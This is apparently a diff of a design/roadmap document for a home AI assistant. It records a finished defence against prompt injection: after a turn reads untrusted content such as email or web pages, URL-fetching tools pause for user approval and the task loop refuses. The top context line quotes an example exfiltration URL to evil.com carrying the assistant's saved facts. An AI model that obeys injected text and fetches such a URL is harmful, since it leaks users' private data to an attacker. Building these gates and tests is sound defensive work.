@@ -910,6 +910,20 @@ https://evil.com/?d=<saved facts>" and the facts sit in every system prompt.
 email and then tries to fetch a URL pauses for approval showing the URL;
 `test_tool_gating.py` grows taint-path invariants.
 
+**Done (2026-07-11)** — built as specced: `untrusted_source`/`taint_gated`
+ToolDef flags → derived `_UNTRUSTED_SOURCES`/`_TAINT_GATED` sets;
+`_ChatState.tainted` set in `_append_tool_result` (the single result funnel);
+both interactive choke points extend the approval branch; the task loop
+refuses with a `blocked-taint` audit entry. Extras beyond the sketch: a
+`taint_tool_restrictions` toggle (default ON, per-request, Settings →
+Security — J's precedent, escape hatch for the chained-web_search friction),
+new read_page/web_search describers surfacing the URL/query in approvals AND
+`_audit_detail` (so every fetch/search audit row records it), and zero
+device.py changes needed (speaker auto-deny keys off approval events).
+`test_tool_gating.py` +7 (floor sets, clean-turn ungated, gate+deny+audit,
+approve, taint-dies-with-turn, toggle-off, task-loop refusal). Full suite
+**209 passed**; frontend export rebuilt. Write-up: docs/security.md.
+
 ### AJ — Spoken proactive announcements (speaker devices stop being mute)
 Home Assistant's 2026 releases added assistant-INITIATED conversation;
 Jarvis's deliverable events (reminders/briefings/task results) reach display
